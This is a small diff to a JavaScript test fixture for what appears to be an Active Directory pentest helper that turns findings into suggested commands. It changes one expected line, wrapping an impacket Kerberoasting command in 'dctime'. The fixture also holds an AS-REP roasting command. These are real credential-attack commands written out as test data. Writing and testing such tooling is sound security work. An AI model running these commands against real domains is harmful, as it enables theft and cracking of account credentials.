@@ -148,7 +148,7 @@ const GOLDEN = [
   ['asrep-roastable', 'Pre-authentication is off for 1 account(s) (mary.williams) - roast them, no credential needed.',
     "impacket-GetNPUsers '<DOMAIN>'/ -dc-ip $DC_IP -usersfile users_domain.txt -no-pass -format hashcat -outputfile asrep.txt"],
   ['kerberoast-available', '2 kerberoastable account(s) not cracked yet (web_svc, sql_svc) - any domain cred can request their tickets.',
-    "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt"],
+    "dctime $DC_IP impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt"],
 ];
 test('golden state: exactly 8 rules fire, every line checked', () => {
   const out = R.evaluate(RULES, stateFor(GOLDEN_CREDS, {credVal: GOLDEN_VAL}));
